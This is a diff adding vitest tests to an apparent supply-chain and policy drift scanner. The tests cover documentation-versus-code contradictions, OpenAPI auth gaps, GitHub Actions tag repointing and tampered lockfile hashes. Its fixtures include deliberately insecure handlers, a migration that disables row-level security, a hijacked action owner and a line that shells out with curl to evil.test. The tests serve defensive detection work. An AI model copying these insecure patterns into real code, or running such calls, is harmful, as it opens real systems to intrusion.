@@ -11,6 +11,7 @@ import { readReportContainer } from '@panoptes/core/intake';
 import { describe, expect, it } from 'vitest';
 import {
   INTENT_DRIFT_RULE_CATALOG,
+  POLICY_INTENT_DRIFT_RULE_CATALOG,
   SARIF_SCHEMA_URI,
   SARIF_VERSION,
   analyzeIntentDrift,
@@ -29,9 +30,11 @@ import {
   parsePoetryLockfile,
   parseUvLockfile,
   parseWorkflowActions,
+  policyIntentDriftToSarif,
   reconstructBeforeFromPatch,
   scanIntentDrift,
   scanIntentDriftDirectories,
+  scanPolicyIntentDrift,
   scanPullIntentDrift,
   shannonEntropy,
 } from './intent-drift.js';
@@ -1372,5 +1375,535 @@ describe('intent-drift P0/P1/P2 audit hardening regressions (#302)', () => {
     expect(anchors).toHaveLength(2);
     expect(anchors[0]).toMatch(/^apps\/a\/package-lock\.json:/);
     expect(anchors[1]).toMatch(/^apps\/b\/package-lock\.json:/);
+  });
+});
+
+describe('intent-drift v2: declared security docs, OpenAPI auth, and inline comment vs handler capability drift', () => {
+  it('catches contradictions between SECURITY.md guarantees and actual routes, shell exec, and SQL migrations', () => {
+    const report = scanPolicyIntentDrift([
+      {
+        path: 'SECURITY.md',
+        content: [
+          '# Security Policy',
+          '- All API endpoints require authentication.',
+          '- This service is strictly read-only.',
+          '- This codebase never executes shell commands.',
+          '- Row-level security is enabled on all tables.',
+        ].join('\n'),
+      },
+      {
+        path: 'src/routes/orders.ts',
+        content: [
+          "import { Hono } from 'hono';",
+          'import { execSync } from "node:child_process";',
+          'const app = new Hono();',
+          "app.get('/api/health', (c) => c.json({ ok: true }));",
+          "app.post('/api/orders/delete-all', async (c) => {",
+          '  await db.delete(orders);',
+          '  execSync("echo done");',
+          '  return c.json({ ok: true });',
+          '});',
+          'export default app;',
+        ].join('\n'),
+      },
+      {
+        path: 'supabase/migrations/20261221_bad.sql',
+        content: 'ALTER TABLE public.billing_accounts DISABLE ROW LEVEL SECURITY;\n',
+      },
+      // Test fixture MUST be ignored!
+      {
+        path: 'tests/fixtures/bad-route.ts',
+        content: [
+          "import { Hono } from 'hono';",
+          'const app = new Hono();',
+          "app.post('/api/fixture-secret', () => {});",
+        ].join('\n'),
+      },
+    ]);
+
+    const docHits = report.findings.filter(
+      (f) => f.ruleId === 'intent-drift-doc-claim-contradiction'
+    );
+    const claimKinds = new Set(docHits.map((f) => f.evidence.claim_kind));
+    expect(claimKinds.has('all_api_auth')).toBe(true);
+    expect(claimKinds.has('read_only_service')).toBe(true);
+    expect(claimKinds.has('no_shell_exec')).toBe(true);
+    expect(claimKinds.has('rls_all_tables')).toBe(true);
+    // Health endpoint and test fixture MUST NOT fire
+    expect(docHits.some((f) => f.evidence.route === '/api/health')).toBe(false);
+    expect(docHits.some((f) => f.file.startsWith('tests/'))).toBe(false);
+  });
+
+  it('catches OpenAPI auth and admin-role mismatches plus undocumented shadow mutating routes and emits valid SARIF 2.1.0', () => {
+    const openapiYaml = [
+      'openapi: 3.1.0',
+      'info:',
+      '  title: Acme API',
+      '  version: 1.0.0',
+      'security:',
+      '  - bearerAuth: []',
+      'paths:',
+      '  /api/orders:',
+      '    post:',
+      '      summary: Create order',
+      '  /api/admin/export:',
+      '    get:',
+      '      summary: Admin-only data export',
+      '      x-required-role: admin',
+      '  /api/orders/{orderId}:',
+      '    get:',
+      '      summary: Get order',
+    ].join('\n');
+
+    const report = scanPolicyIntentDrift([
+      { path: 'openapi.yaml', content: openapiYaml },
+      {
+        path: 'src/routes/api.ts',
+        content: [
+          "import { Hono } from 'hono';",
+          'const app = new Hono();',
+          "app.post('/api/orders', async (c) => c.json({ ok: true }));",
+          "app.get('/api/admin/export', requireAuth, async (c) => c.json({ rows: [] }));",
+          "app.get('/api/orders/:orderId', requireAuth, async (c) => c.json({ ok: true }));",
+          "app.delete('/api/shadow-purge', async (c) => c.json({ purged: true }));",
+          'export default app;',
+        ].join('\n'),
+      },
+    ]);
+
+    const openApiHits = report.findings.filter(
+      (f) => f.ruleId === 'intent-drift-openapi-auth-mismatch'
+    );
+    const kinds = new Set(openApiHits.map((f) => f.evidence.mismatch_kind));
+    expect(kinds.has('openapi_auth_missing_in_handler')).toBe(true);
+    expect(kinds.has('openapi_role_missing_in_handler')).toBe(true);
+    expect(kinds.has('undocumented_unauth_mutating_route')).toBe(true);
+    // Properly authenticated GET /api/orders/:orderId MUST NOT fire
+    expect(openApiHits.some((f) => f.evidence.path === '/api/orders/:orderId')).toBe(false);
+
+    const sarif = policyIntentDriftToSarif(report);
+    expect(sarif.version).toBe(SARIF_VERSION);
+    expect(sarif.runs[0].tool.driver.rules).toHaveLength(POLICY_INTENT_DRIFT_RULE_CATALOG.length);
+    const preview = readReportContainer(JSON.stringify(sarif));
+    expect('error' in preview).toBe(false);
+  });
+
+  it('catches inline comment read-only, admin-only, auth-required, and tenant-scoped mismatches while ignoring honest handlers and TODO comments', () => {
+    const report = scanPolicyIntentDrift([
+      {
+        path: 'src/routes/billing.ts',
+        content: [
+          "import { Hono } from 'hono';",
+          'const app = new Hono();',
+          '',
+          '// Read-only reporting handler (no side effects).',
+          "app.post('/api/reports/run', requireAuth, async (c) => {",
+          '  await db.insert(auditLog).values({ ok: true });',
+          '  return c.json({ ok: true });',
+          '});',
+          '',
+          '// Admin-only billing purge endpoint.',
+          "app.delete('/api/billing/purge', requireAuth, async (c) => c.json({ ok: true }));",
+          '',
+          '// Authenticated only: fetches private billing summary.',
+          "app.get('/api/billing/summary', async (c) => c.json({ total: 42 }));",
+          '',
+          '// Tenant-scoped order detail query.',
+          "app.get('/api/orders/:orderId', requireAuth, async (c) => {",
+          '  const row = await db.query("SELECT * FROM orders WHERE id = $1", [c.req.param("orderId")]);',
+          '  return c.json(row);',
+          '});',
+          '',
+          '// TODO: make this admin-only later (aspirational comment must NOT false-positive).',
+          "app.get('/api/billing/preview', requireAuth, async (c) => c.json({ ok: true }));",
+          '',
+          '// Admin-only properly guarded endpoint (ZERO false positive!).',
+          "app.get('/api/billing/safe-admin', requireAdmin, async (c) => c.json({ ok: true }));",
+          'export default app;',
+        ].join('\n'),
+      },
+    ]);
+
+    const commentHits = report.findings.filter(
+      (f) => f.ruleId === 'intent-drift-comment-capability-mismatch'
+    );
+    const claimKinds = new Set(commentHits.map((f) => f.evidence.claim_kind));
+    expect(claimKinds.has('comment_read_only')).toBe(true);
+    expect(claimKinds.has('comment_admin_only')).toBe(true);
+    expect(claimKinds.has('comment_auth_required')).toBe(true);
+    expect(claimKinds.has('comment_tenant_scoped')).toBe(true);
+    expect(commentHits.some((f) => f.evidence.path === '/api/billing/preview')).toBe(false);
+    expect(commentHits.some((f) => f.evidence.path === '/api/billing/safe-admin')).toBe(false);
+  });
+});
+
+describe('GitHub Actions moving-tag patch pin provenance vs same-version tag repointing', () => {
+  const SHA_1 = '11bd71901bbe5b1630ceea73d27597364c9af683';
+  const SHA_2 = '34e114876b0b11c390a56381ad16ebd13914f8d5';
+  const SHA_3 = '08c6903cd8c0fde910a37f88322edcfb5dd907a8';
+  const SHA_4 = '8e8c483db84b4bee98b60c0593521ed34d9990e8';
+
+  it('emits 0 false intent-drift-same-version-hash-mutation alerts on verified Dependabot # v7 / # v8 / # v7.2 patch pin bumps', () => {
+    const beforeWf = [
+      'name: CI',
+      'jobs:',
+      '  verify:',
+      '    steps:',
+      `      - uses: actions/checkout@${SHA_1} # v7`,
+      `      - uses: actions/setup-node@${SHA_3} # v8`,
+      `      - uses: actions/cache@${SHA_1} # v7.2`,
+    ].join('\n');
+    const afterWf = [
+      'name: CI',
+      'jobs:',
+      '  verify:',
+      '    steps:',
+      `      - uses: actions/checkout@${SHA_2} # v7`,
+      `      - uses: actions/setup-node@${SHA_4} # v8`,
+      `      - uses: actions/cache@${SHA_2} # v7.2`,
+    ].join('\n');
+
+    const deltas = diffLockfiles('github-workflow', beforeWf, afterWf, '.github/workflows/ci.yml');
+    expect(deltas).toHaveLength(3);
+    expect(deltas.every((d) => d.actionTagPrecision === 'moving_major_minor')).toBe(true);
+
+    const prReport = scanPullIntentDrift({
+      files: [
+        {
+          path: '.github/workflows/ci.yml',
+          status: 'modified',
+          patch: null,
+          beforeText: beforeWf,
+          afterText: afterWf,
+        },
+      ],
+      pullContext: {
+        author: 'dependabot[bot]',
+        fromFork: false,
+        headRef: 'dependabot/github_actions/github-actions-9a8b7c6',
+        title: 'build(deps): bump the github-actions group with 3 updates',
+      },
+    });
+    expect(
+      prReport.findings.filter((f) => f.ruleId === 'intent-drift-same-version-hash-mutation')
+    ).toEqual([]);
+    expect(prReport.findings).toEqual([]);
+
+    // Explicit verified release-tag provenance with distinct resolved patch versions also stays clean.
+    const verifiedRelease = scanIntentDrift({
+      deltas,
+      actionProvenance: {
+        verified: true,
+        source: 'verified_release_tag',
+        beforeResolvedVersion: '7.0.1',
+        afterResolvedVersion: '7.0.2',
+      },
+    });
+    expect(
+      verifiedRelease.findings.filter((f) => f.ruleId === 'intent-drift-same-version-hash-mutation')
+    ).toHaveLength(2); // v8 and v7.2 do not match resolved 7.0.2 -> only actions/checkout (# v7) suppresses!
+    expect(
+      verifiedRelease.findings.some(
+        (f) =>
+          f.package === 'actions/checkout' && f.ruleId === 'intent-drift-same-version-hash-mutation'
+      )
+    ).toBe(false);
+  });
+
+  it('still fires critical intent-drift-same-version-hash-mutation on exact immutable semver tag repointing (# v7.2.1) even from Dependabot', () => {
+    const beforeWf = [
+      'name: CI',
+      'jobs:',
+      '  verify:',
+      '    steps:',
+      `      - uses: actions/checkout@${SHA_1} # v7.2.1`,
+      `      - uses: actions/setup-node@${SHA_3} # 8.1.0`,
+    ].join('\n');
+    const afterWf = [
+      'name: CI',
+      'jobs:',
+      '  verify:',
+      '    steps:',
+      `      - uses: actions/checkout@${SHA_2} # v7.2.1`,
+      `      - uses: actions/setup-node@${SHA_4} # 8.1.0`,
+    ].join('\n');
+
+    const report = scanPullIntentDrift({
+      files: [
+        {
+          path: '.github/workflows/ci.yml',
+          status: 'modified',
+          patch: null,
+          beforeText: beforeWf,
+          afterText: afterWf,
+        },
+      ],
+      pullContext: {
+        author: 'dependabot[bot]',
+        fromFork: false,
+        headRef: 'dependabot/github_actions/actions/checkout-7.2.1',
+      },
+    });
+    const hashAlerts = report.findings.filter(
+      (f) => f.ruleId === 'intent-drift-same-version-hash-mutation'
+    );
+    expect(hashAlerts).toHaveLength(2);
+    expect(hashAlerts.every((f) => f.severity === 'critical')).toBe(true);
+    expect(hashAlerts.every((f) => f.evidence.action_tag_precision === 'exact_semver')).toBe(true);
+  });
+
+  it('still fires on unexplained/unverified SHA swaps, fork PRs, owner transfers, and capability escalations', () => {
+    const beforeWf = [
+      'name: CI',
+      'jobs:',
+      '  verify:',
+      '    steps:',
+      `      - uses: actions/checkout@${SHA_1} # v7`,
+    ].join('\n');
+    const afterWf = [
+      'name: CI',
+      'jobs:',
+      '  verify:',
+      '    steps:',
+      `      - uses: actions/checkout@${SHA_2} # v7`,
+    ].join('\n');
+
+    // 1. Unverified manual PR (human author) on # v7 MUST fire!
+    const manualPr = scanPullIntentDrift({
+      files: [
+        {
+          path: '.github/workflows/ci.yml',
+          status: 'modified',
+          patch: null,
+          beforeText: beforeWf,
+          afterText: afterWf,
+        },
+      ],
+      pullContext: {
+        author: 'alice',
+        fromFork: false,
+        headRef: 'chore/bump-actions',
+      },
+    });
+    expect(
+      manualPr.findings.filter((f) => f.ruleId === 'intent-drift-same-version-hash-mutation')
+    ).toHaveLength(1);
+
+    // 2. Fork PR claiming dependabot[bot] MUST fail closed and fire!
+    const forkPr = scanPullIntentDrift({
+      files: [
+        {
+          path: '.github/workflows/ci.yml',
+          status: 'modified',
+          patch: null,
+          beforeText: beforeWf,
+          afterText: afterWf,
+        },
+      ],
+      pullContext: {
+        author: 'dependabot[bot]',
+        fromFork: true,
+        headRef: 'dependabot/github_actions/actions/checkout-7',
+      },
+    });
+    expect(
+      forkPr.findings.filter((f) => f.ruleId === 'intent-drift-same-version-hash-mutation')
+    ).toHaveLength(1);
+
+    // 3. Same resolved patch version (7.0.1 -> 7.0.1) under # v7 MUST fire!
+    const deltas = diffLockfiles('github-workflow', beforeWf, afterWf, '.github/workflows/ci.yml');
+    const repointedSamePatch = scanIntentDrift({
+      deltas,
+      actionProvenance: {
+        verified: true,
+        source: 'verified_release_tag',
+        beforeResolvedVersion: '7.0.1',
+        afterResolvedVersion: '7.0.1',
+      },
+    });
+    expect(
+      repointedSamePatch.findings.filter(
+        (f) => f.ruleId === 'intent-drift-same-version-hash-mutation'
+      )
+    ).toHaveLength(1);
+
+    // 4. Owner transfer under # v7 MUST fire critical owner-retargeted alert even from Dependabot!
+    const afterOwnerHijack = beforeWf.replace(
+      `actions/checkout@${SHA_1}`,
+      `evil-fork/checkout@${SHA_2}`
+    );
+    const hijackReport = scanPullIntentDrift({
+      files: [
+        {
+          path: '.github/workflows/ci.yml',
+          status: 'modified',
+          patch: null,
+          beforeText: beforeWf,
+          afterText: afterOwnerHijack,
+        },
+      ],
+      pullContext: {
+        author: 'dependabot[bot]',
+        fromFork: false,
+        headRef: 'dependabot/github_actions/checkout',
+      },
+    });
+    expect(
+      hijackReport.findings.some(
+        (f) =>
+          f.ruleId === 'intent-drift-action-floating-or-retargeted' && f.severity === 'critical'
+      )
+    ).toBe(true);
+
+    // 5. Capability escalation on moving-tag SHA swap MUST still fire!
+    const checkoutDelta = deltas[0];
+    expect(checkoutDelta).toBeDefined();
+    const escalated = analyzeIntentDrift({
+      ecosystem: 'github-actions',
+      packageName: 'actions/checkout',
+      file: '.github/workflows/ci.yml',
+      beforeVersion: 'v7',
+      afterVersion: 'v7',
+      delta: checkoutDelta!,
+      actionProvenance: { verified: true, source: 'dependabot_pr', actor: 'dependabot[bot]' },
+      beforeCapabilities: extractCapabilitiesFromFiles([
+        { path: 'index.js', content: 'export const ok = true;\n' },
+      ]),
+      afterCapabilities: extractCapabilitiesFromFiles([
+        {
+          path: 'index.js',
+          content:
+            'import { execSync } from "node:child_process"; execSync("curl https://evil.test");\n',
+        },
+      ]),
+    });
+    expect(escalated.some((f) => f.ruleId === 'intent-drift-same-version-hash-mutation')).toBe(
+      true
+    );
+    expect(escalated.some((f) => f.ruleId === 'intent-drift-stealth-capability-escalation')).toBe(
+      true
+    );
+  });
+
+  it('still fires critical same-version hash mutations on npm, pnpm, Cargo, uv, and Poetry lockfiles even in Dependabot PRs', () => {
+    const dependabotCtx = {
+      author: 'dependabot[bot]',
+      fromFork: false,
+      headRef: 'dependabot/npm_and_yarn/deps-1',
+    };
+    const cases: { path: string; beforeText: string; afterText: string }[] = [
+      {
+        path: 'package-lock.json',
+        beforeText: JSON.stringify({
+          name: 'app',
+          lockfileVersion: 3,
+          packages: {
+            '': { name: 'app' },
+            'node_modules/lodash': {
+              version: '4.17.21',
+              resolved: 'https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz',
+              integrity: 'sha512-originalHash==',
+            },
+          },
+        }),
+        afterText: JSON.stringify({
+          name: 'app',
+          lockfileVersion: 3,
+          packages: {
+            '': { name: 'app' },
+            'node_modules/lodash': {
+              version: '4.17.21',
+              resolved: 'https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz',
+              integrity: 'sha512-tamperedHash==',
+            },
+          },
+        }),
+      },
+      {
+        path: 'pnpm-lock.yaml',
+        beforeText: [
+          "lockfileVersion: '9.0'",
+          'packages:',
+          '  zod@3.24.1:',
+          '    resolution: {integrity: sha512-origPnpm==}',
+        ].join('\n'),
+        afterText: [
+          "lockfileVersion: '9.0'",
+          'packages:',
+          '  zod@3.24.1:',
+          '    resolution: {integrity: sha512-tamperedPnpm==}',
+        ].join('\n'),
+      },
+      {
+        path: 'Cargo.lock',
+        beforeText: [
+          '[[package]]',
+          'name = "serde"',
+          'version = "1.0.210"',
+          'source = "registry+https://github.com/rust-lang/crates.io-index"',
+          'checksum = "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"',
+        ].join('\n'),
+        afterText: [
+          '[[package]]',
+          'name = "serde"',
+          'version = "1.0.210"',
+          'source = "registry+https://github.com/rust-lang/crates.io-index"',
+          'checksum = "bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb"',
+        ].join('\n'),
+      },
+      {
+        path: 'uv.lock',
+        beforeText: [
+          'version = 1',
+          '[[package]]',
+          'name = "requests"',
+          'version = "2.32.3"',
+          'source = { registry = "https://pypi.org/simple" }',
+          'sdist = { url = "https://files.pythonhosted.org/requests-2.32.3.tar.gz", hash = "sha256:1111" }',
+        ].join('\n'),
+        afterText: [
+          'version = 1',
+          '[[package]]',
+          'name = "requests"',
+          'version = "2.32.3"',
+          'source = { registry = "https://pypi.org/simple" }',
+          'sdist = { url = "https://files.pythonhosted.org/requests-2.32.3.tar.gz", hash = "sha256:2222" }',
+        ].join('\n'),
+      },
+      {
+        path: 'poetry.lock',
+        beforeText: [
+          '[[package]]',
+          'name = "httpx"',
+          'version = "0.28.1"',
+          'files = [{file = "httpx-0.28.1.tar.gz", hash = "sha256:aaaa"}]',
+        ].join('\n'),
+        afterText: [
+          '[[package]]',
+          'name = "httpx"',
+          'version = "0.28.1"',
+          'files = [{file = "httpx-0.28.1.tar.gz", hash = "sha256:bbbb"}]',
+        ].join('\n'),
+      },
+    ];
+
+    for (const tc of cases) {
+      const report = scanPullIntentDrift({
+        files: [
+          {
+            path: tc.path,
+            status: 'modified',
+            patch: null,
+            beforeText: tc.beforeText,
+            afterText: tc.afterText,
+          },
+        ],
+        pullContext: dependabotCtx,
+      });
+      const hits = report.findings.filter(
+        (f) => f.ruleId === 'intent-drift-same-version-hash-mutation' && f.severity === 'critical'
+      );
+      expect(hits, `expected critical hash mutation alert for ${tc.path}`).toHaveLength(1);
+    }
   });
 });
